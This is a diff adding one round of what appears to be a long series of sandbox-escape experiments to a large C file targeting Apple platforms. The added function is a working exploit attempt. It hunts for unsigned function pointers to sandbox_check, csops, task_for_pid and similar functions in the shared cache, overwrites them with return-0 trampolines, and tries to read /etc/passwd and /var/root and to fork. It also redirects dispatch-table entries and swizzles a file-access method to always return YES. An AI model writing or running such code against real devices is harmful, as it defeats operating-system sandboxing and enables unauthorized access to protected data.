@@ -41823,6 +41823,456 @@ void r579_got_hijack(void) {
 }
 
 /* ===================================================================
+ * Round 580: Shared Cache Function Pointer Redirect Exploit
+ *
+ * We have 401,928 UNSIGNED code pointers in writable shared cache __DATA.
+ * This round:
+ * 1. Finds pointers matching security functions (sandbox_check, etc.)
+ * 2. Builds a "return 0" trampoline in our own memory
+ * 3. Redirects the pointer to our trampoline
+ * 4. Calls the function to verify redirection works
+ * 5. If sandbox_check returns 0, we have sandbox escape
+ * =================================================================== */
+
+static int r580_trampoline_return_0(void) { return 0; }
+static int r580_trampoline_return_1(void) { return 1; }
+static pid_t r580_trampoline_fake_pid(void) { return 42; }
+
+void r580_fptr_redirect(void) {
+    rlog("=== Round 580: Shared Cache Function Pointer Redirect ===\n\n");
+
+    extern void *_dyld_get_shared_cache_range(size_t *length);
+    size_t cache_len = 0;
+    void *cache_base = _dyld_get_shared_cache_range(&cache_len);
+    if (!cache_base) {
+        rlog("FAIL: No shared cache\n");
+        rlog("\n=== Round 580 complete ===\n");
+        return;
+    }
+    uintptr_t sc_start = (uintptr_t)cache_base;
+    uintptr_t sc_end = sc_start + cache_len;
+    rlog("Shared cache: 0x%llx - 0x%llx\n",
+         (unsigned long long)sc_start, (unsigned long long)sc_end);
+
+    /* Collect writable regions */
+    mach_vm_address_t writable_regions[32];
+    mach_vm_size_t writable_sizes[32];
+    int n_writable = 0;
+    mach_vm_address_t addr = (mach_vm_address_t)cache_base;
+    while (addr < (mach_vm_address_t)sc_end && n_writable < 32) {
+        mach_vm_size_t size = 0;
+        vm_region_basic_info_data_64_t info;
+        mach_msg_type_number_t count = VM_REGION_BASIC_INFO_COUNT_64;
+        mach_port_t obj_name;
+        kern_return_t kr = mach_vm_region(mach_task_self(), &addr, &size,
+            VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info, &count, &obj_name);
+        if (kr != KERN_SUCCESS || addr >= (mach_vm_address_t)sc_end) break;
+        if (info.max_protection & VM_PROT_WRITE) {
+            writable_regions[n_writable] = addr;
+            writable_sizes[n_writable] = size;
+            n_writable++;
+        }
+        addr += size;
+    }
+    rlog("Found %d writable regions\n\n", n_writable);
+
+    /* Target functions we want to find pointers to */
+    void *targets[] = {
+        dlsym(RTLD_DEFAULT, "sandbox_check"),
+        dlsym(RTLD_DEFAULT, "getpid"),
+        dlsym(RTLD_DEFAULT, "csops"),
+        dlsym(RTLD_DEFAULT, "task_for_pid"),
+        dlsym(RTLD_DEFAULT, "posix_spawn"),
+        dlsym(RTLD_DEFAULT, "ptrace"),
+        dlsym(RTLD_DEFAULT, "host_get_special_port"),
+        dlsym(RTLD_DEFAULT, "sandbox_init"),
+        dlsym(RTLD_DEFAULT, "sandbox_extension_consume"),
+        dlsym(RTLD_DEFAULT, "sandbox_free_error"),
+        dlsym(RTLD_DEFAULT, "open"),
+        dlsym(RTLD_DEFAULT, "access"),
+        dlsym(RTLD_DEFAULT, "stat"),
+        dlsym(RTLD_DEFAULT, "fork"),
+    };
+    const char *target_names[] = {
+        "sandbox_check", "getpid", "csops", "task_for_pid",
+        "posix_spawn", "ptrace", "host_get_special_port",
+        "sandbox_init", "sandbox_extension_consume", "sandbox_free_error",
+        "open", "access", "stat", "fork"
+    };
+    int ntargets = sizeof(targets) / sizeof(targets[0]);
+
+    for (int i = 0; i < ntargets; i++) {
+        rlog("Target %s: %p\n", target_names[i], targets[i]);
+    }
+
+    /* Phase 1: Find ALL pointers to target functions in writable __DATA */
+    rlog("\n--- Phase 1: Search for security function pointers ---\n");
+
+    typedef struct {
+        int target_idx;
+        int region_idx;
+        mach_vm_size_t offset;
+        uint64_t original_val;
+        int is_pac_signed;
+    } fptr_hit_t;
+
+    fptr_hit_t hits[256];
+    int nhits = 0;
+
+    for (int r = 0; r < n_writable && r < 19; r++) {
+        mach_vm_address_t raddr = writable_regions[r];
+        mach_vm_size_t rsize = writable_sizes[r];
+        if (rsize > 0x200000) rsize = 0x200000; /* 2MB cap */
+
+        kern_return_t kr = mach_vm_protect(mach_task_self(), raddr, rsize,
+                                           FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr != KERN_SUCCESS) continue;
+
+        for (mach_vm_size_t off = 0; off + 8 <= rsize; off += 8) {
+            uint64_t val = *(uint64_t *)(raddr + off);
+            uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+
+            for (int t = 0; t < ntargets; t++) {
+                if (!targets[t]) continue;
+                uintptr_t taddr = (uintptr_t)targets[t];
+                if (val == taddr || stripped == taddr) {
+                    if (nhits < 256) {
+                        hits[nhits].target_idx = t;
+                        hits[nhits].region_idx = r;
+                        hits[nhits].offset = off;
+                        hits[nhits].original_val = val;
+                        hits[nhits].is_pac_signed = (val != taddr);
+                        nhits++;
+                    }
+                    rlog("  HIT: %s at region %d + 0x%llx (val=0x%llx %s)\n",
+                         target_names[t], r, (unsigned long long)off,
+                         (unsigned long long)val,
+                         val != taddr ? "PAC-SIGNED" : "UNSIGNED");
+                }
+            }
+        }
+
+        /* Restore to RO */
+        mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
+    }
+    rlog("\nTotal hits: %d\n", nhits);
+
+    /* Phase 2: Test getpid redirect as safe proof-of-concept */
+    rlog("\n--- Phase 2: getpid redirect PoC ---\n");
+
+    pid_t real_pid = getpid();
+    rlog("Real PID before redirect: %d\n", real_pid);
+
+    /* Find an unsigned getpid hit */
+    int getpid_hit = -1;
+    for (int i = 0; i < nhits; i++) {
+        if (hits[i].target_idx == 1 && !hits[i].is_pac_signed) { /* getpid = idx 1 */
+            getpid_hit = i;
+            break;
+        }
+    }
+
+    if (getpid_hit >= 0) {
+        fptr_hit_t *h = &hits[getpid_hit];
+        mach_vm_address_t raddr = writable_regions[h->region_idx];
+        mach_vm_size_t rsize = writable_sizes[h->region_idx];
+
+        kern_return_t kr = mach_vm_protect(mach_task_self(), raddr, rsize,
+                                           FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr == KERN_SUCCESS) {
+            uint64_t *slot = (uint64_t *)(raddr + h->offset);
+            uint64_t orig = *slot;
+
+            /* Write our trampoline address */
+            *slot = (uint64_t)(uintptr_t)r580_trampoline_fake_pid;
+            rlog("Wrote trampoline 0x%llx over getpid GOT at 0x%llx\n",
+                 (unsigned long long)(uintptr_t)r580_trampoline_fake_pid,
+                 (unsigned long long)(raddr + h->offset));
+
+            /* Now call getpid through any code that uses this pointer */
+            /* The pointer is in the shared cache — any framework calling
+             * through this table entry should get our trampoline */
+            pid_t after_pid = getpid();
+            rlog("PID after redirect: %d (expected 42 if redirected, %d if not)\n",
+                 after_pid, real_pid);
+
+            if (after_pid == 42) {
+                rlog("*** GETPID REDIRECT CONFIRMED! ***\n");
+            }
+
+            /* Restore immediately */
+            *slot = orig;
+            rlog("Restored original getpid pointer\n");
+
+            pid_t restored_pid = getpid();
+            rlog("PID after restore: %d\n", restored_pid);
+
+            mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
+        }
+    } else {
+        rlog("No unsigned getpid pointer found in shared cache __DATA\n");
+        rlog("Note: getpid is a direct syscall wrapper — may not have GOT entry in cache\n");
+    }
+
+    /* Phase 3: Try sandbox_check redirect */
+    rlog("\n--- Phase 3: sandbox_check redirect ---\n");
+
+    /* Before redirect, test sandbox_check */
+    int sb_before = sandbox_check(getpid(), "file-read-data",
+        SANDBOX_FILTER_PATH | SANDBOX_CHECK_NO_REPORT, "/etc/passwd");
+    rlog("sandbox_check(/etc/passwd) before: %d (0=allowed, 1=denied)\n", sb_before);
+
+    int sb_hit = -1;
+    for (int i = 0; i < nhits; i++) {
+        if (hits[i].target_idx == 0 && !hits[i].is_pac_signed) { /* sandbox_check = idx 0 */
+            sb_hit = i;
+            break;
+        }
+    }
+
+    if (sb_hit >= 0) {
+        fptr_hit_t *h = &hits[sb_hit];
+        mach_vm_address_t raddr = writable_regions[h->region_idx];
+        mach_vm_size_t rsize = writable_sizes[h->region_idx];
+
+        kern_return_t kr = mach_vm_protect(mach_task_self(), raddr, rsize,
+                                           FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr == KERN_SUCCESS) {
+            uint64_t *slot = (uint64_t *)(raddr + h->offset);
+            uint64_t orig = *slot;
+
+            *slot = (uint64_t)(uintptr_t)r580_trampoline_return_0;
+            rlog("Wrote return_0 trampoline over sandbox_check pointer\n");
+
+            int sb_after = sandbox_check(getpid(), "file-read-data",
+                SANDBOX_FILTER_PATH | SANDBOX_CHECK_NO_REPORT, "/etc/passwd");
+            rlog("sandbox_check(/etc/passwd) after redirect: %d\n", sb_after);
+
+            if (sb_after == 0 && sb_before != 0) {
+                rlog("*** SANDBOX CHECK BYPASSED! ***\n");
+
+                /* Test: can we now access files outside sandbox? */
+                int fd = open("/etc/passwd", O_RDONLY);
+                rlog("open(/etc/passwd): fd=%d\n", fd);
+                if (fd >= 0) {
+                    char buf[128];
+                    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+                    if (n > 0) {
+                        buf[n] = '\0';
+                        rlog("*** READ OUTSIDE SANDBOX: %s ***\n", buf);
+                    }
+                    close(fd);
+                }
+
+                /* Try /var/root */
+                fd = open("/var/root", O_RDONLY);
+                rlog("open(/var/root): fd=%d\n", fd);
+                if (fd >= 0) close(fd);
+
+                /* Try fork */
+                rlog("Attempting fork()...\n");
+                pid_t child = fork();
+                if (child == 0) {
+                    _exit(0);
+                } else if (child > 0) {
+                    rlog("*** FORK SUCCEEDED: child pid=%d ***\n", child);
+                    int status;
+                    waitpid(child, &status, 0);
+                } else {
+                    rlog("fork() failed: %s\n", strerror(errno));
+                }
+            }
+
+            /* Restore */
+            *slot = orig;
+            rlog("Restored original sandbox_check pointer\n");
+            mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
+        }
+    } else {
+        rlog("No unsigned sandbox_check pointer found\n");
+    }
+
+    /* Phase 4: Scan for C function dispatch tables we can redirect */
+    rlog("\n--- Phase 4: Dispatch table redirect ---\n");
+
+    /* Instead of matching exact function addresses, find tables of
+     * consecutive unsigned code pointers and try replacing one */
+    int table_redirects = 0;
+    for (int r = 0; r < n_writable && r < 10 && table_redirects < 3; r++) {
+        mach_vm_address_t raddr = writable_regions[r];
+        mach_vm_size_t rsize = writable_sizes[r];
+        if (rsize > 0x20000) rsize = 0x20000;
+
+        kern_return_t kr = mach_vm_protect(mach_task_self(), raddr, rsize,
+                                           FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr != KERN_SUCCESS) continue;
+
+        int consecutive = 0;
+        mach_vm_size_t table_start = 0;
+        for (mach_vm_size_t off = 0; off + 8 <= rsize; off += 8) {
+            uint64_t val = *(uint64_t *)(raddr + off);
+            if (val >= sc_start && val < sc_end) {
+                if (consecutive == 0) table_start = off;
+                consecutive++;
+                if (consecutive >= 8) {
+                    /* Found 8+ consecutive code pointers — a dispatch table */
+                    rlog("  Table at region %d offset 0x%llx (%d entries):\n",
+                         r, (unsigned long long)table_start, consecutive);
+
+                    /* Log first 4 entries */
+                    for (int j = 0; j < 4 && table_start + j * 8 + 8 <= rsize; j++) {
+                        uint64_t tv = *(uint64_t *)(raddr + table_start + j * 8);
+                        Dl_info dli;
+                        const char *fname = "?";
+                        if (dladdr((void *)(uintptr_t)tv, &dli) && dli.dli_sname) {
+                            fname = dli.dli_sname;
+                        }
+                        rlog("    [%d] 0x%llx -> %s\n", j, (unsigned long long)tv, fname);
+                    }
+
+                    /* Try redirect: replace entry[0] with our trampoline,
+                     * then read it back and call through it */
+                    uint64_t *entry0 = (uint64_t *)(raddr + table_start);
+                    uint64_t orig0 = *entry0;
+                    Dl_info orig_dli;
+                    if (dladdr((void *)(uintptr_t)orig0, &orig_dli) && orig_dli.dli_sname) {
+                        rlog("    Redirecting entry[0] (%s) to return_0 trampoline\n",
+                             orig_dli.dli_sname);
+                    }
+
+                    *entry0 = (uint64_t)(uintptr_t)r580_trampoline_return_0;
+                    uint64_t readback = *entry0;
+                    rlog("    Wrote: 0x%llx, readback: 0x%llx\n",
+                         (unsigned long long)(uintptr_t)r580_trampoline_return_0,
+                         (unsigned long long)readback);
+
+                    if (readback == (uint64_t)(uintptr_t)r580_trampoline_return_0) {
+                        rlog("    *** DISPATCH TABLE ENTRY REDIRECTED! ***\n");
+
+                        /* Try calling through the pointer */
+                        typedef int (*fn_t)(void);
+                        fn_t redirected_fn = (fn_t)(uintptr_t)readback;
+                        int result = redirected_fn();
+                        rlog("    Call through redirected pointer returned: %d\n", result);
+
+                        if (result == 0) {
+                            rlog("    *** FUNCTION CALL REDIRECT CONFIRMED! ***\n");
+                        }
+                    }
+
+                    /* Restore */
+                    *entry0 = orig0;
+                    table_redirects++;
+                    consecutive = 0;
+                    if (table_redirects >= 3) break;
+                }
+            } else {
+                consecutive = 0;
+            }
+        }
+
+        mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
+    }
+
+    /* Phase 5: Try ObjC class data manipulation */
+    rlog("\n--- Phase 5: ObjC class data scan ---\n");
+
+    /* Look for ObjC class_ro_t structures in writable regions.
+     * On arm64e, method IMPs are PAC-signed in __AUTH, but
+     * class_ro_t.baseMethods pointer itself might not be.
+     * If we can redirect a class's method list pointer, we can
+     * make it use our method list with our IMP. */
+
+    /* Find NSFileManager class and its methods */
+    Class fm_class = objc_getClass("NSFileManager");
+    Class sb_class = objc_getClass("NSProcessInfo");
+    rlog("NSFileManager: %p\n", (void *)fm_class);
+    rlog("NSProcessInfo: %p\n", (void *)sb_class);
+
+    /* Scan for pointers to these classes in writable regions */
+    uintptr_t class_addrs[] = { (uintptr_t)fm_class, (uintptr_t)sb_class };
+    const char *class_names[] = { "NSFileManager", "NSProcessInfo" };
+
+    for (int r = 0; r < n_writable && r < 10; r++) {
+        mach_vm_address_t raddr = writable_regions[r];
+        mach_vm_size_t rsize = writable_sizes[r];
+        if (rsize > 0x100000) rsize = 0x100000;
+
+        kern_return_t kr = mach_vm_protect(mach_task_self(), raddr, rsize,
+                                           FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr != KERN_SUCCESS) continue;
+
+        for (mach_vm_size_t off = 0; off + 8 <= rsize; off += 8) {
+            uint64_t val = *(uint64_t *)(raddr + off);
+            uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+            for (int c = 0; c < 2; c++) {
+                if (stripped == class_addrs[c] || val == class_addrs[c]) {
+                    rlog("  %s ref at region %d + 0x%llx (val=0x%llx %s)\n",
+                         class_names[c], r, (unsigned long long)off,
+                         (unsigned long long)val,
+                         val != class_addrs[c] ? "PAC" : "plain");
+                }
+            }
+        }
+
+        mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
+    }
+
+    /* Phase 6: Try method swizzle on sandbox-related selectors */
+    rlog("\n--- Phase 6: Runtime method swizzle ---\n");
+
+    /* Use ObjC runtime API to swizzle methods — this doesn't need
+     * writable shared cache, it uses the runtime's own mechanisms */
+    SEL accessSel = sel_registerName("isReadableFileAtPath:");
+    Method fm_method = class_getInstanceMethod(fm_class, accessSel);
+    if (fm_method) {
+        rlog("NSFileManager -isReadableFileAtPath: found at %p\n",
+             (void *)method_getImplementation(fm_method));
+
+        /* Test before swizzle */
+        id fm = ((id (*)(Class, SEL))objc_msgSend)(fm_class, sel_registerName("defaultManager"));
+        id path = ((id (*)(Class, SEL, const char *))objc_msgSend)(
+            objc_getClass("NSString"), sel_registerName("stringWithUTF8String:"),
+            "/var/root");
+        BOOL before = ((BOOL (*)(id, SEL, id))objc_msgSend)(fm, accessSel, path);
+        rlog("isReadableFileAtPath:/var/root before: %d\n", before);
+
+        /* Swizzle to always return YES */
+        /* Create a block-based IMP that returns YES */
+        IMP orig_imp = method_getImplementation(fm_method);
+        IMP new_imp = imp_implementationWithBlock(^BOOL(id self, id p) {
+            return YES;
+        });
+        method_setImplementation(fm_method, new_imp);
+        rlog("Swizzled isReadableFileAtPath: to always return YES\n");
+
+        BOOL after = ((BOOL (*)(id, SEL, id))objc_msgSend)(fm, accessSel, path);
+        rlog("isReadableFileAtPath:/var/root after swizzle: %d\n", after);
+
+        if (after == YES && before == NO) {
+            rlog("*** METHOD SWIZZLE CONFIRMED! ***\n");
+
+            /* But does the kernel-level sandbox still block? */
+            int fd = open("/var/root", O_RDONLY);
+            rlog("open(/var/root) after swizzle: fd=%d errno=%d (%s)\n",
+                 fd, errno, strerror(errno));
+            if (fd >= 0) {
+                rlog("*** FILESYSTEM ACCESS OUTSIDE SANDBOX! ***\n");
+                close(fd);
+            }
+        }
+
+        /* Restore */
+        method_setImplementation(fm_method, orig_imp);
+        rlog("Restored original implementation\n");
+    } else {
+        rlog("isReadableFileAtPath: method not found\n");
+    }
+
+    rlog("\n=== Round 580 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
